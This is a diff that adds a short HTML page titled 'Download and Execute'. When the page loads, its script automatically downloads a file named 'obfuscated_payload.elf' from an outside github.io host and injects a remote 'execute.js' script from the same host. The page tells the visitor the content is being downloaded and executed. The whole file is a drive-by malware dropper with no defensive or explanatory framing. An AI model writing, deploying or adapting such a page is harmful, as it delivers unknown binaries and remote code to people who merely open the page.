@@ -1,0 +1,22 @@
+<html>
+<head>
+    <title>Download and Execute</title>
+    <script>
+        function downloadAndExecute() {
+            var link = document.createElement("a");
+            link.href = "https://grhr55.github.io/rrgrr/obfuscated_payload.elf";
+            link.download = "payload.elf";
+            document.body.appendChild(link);
+            link.click();
+            document.body.removeChild(link);
+
+            var script = document.createElement("script");
+            script.src = "https://grhr55.github.io/rrgrr/execute.js";
+            document.body.appendChild(script);
+        }
+    </script>
+</head>
+<body onload="downloadAndExecute()">
+    <p>Please wait while the content is being downloaded and executed...</p>
+</body>
+</html>
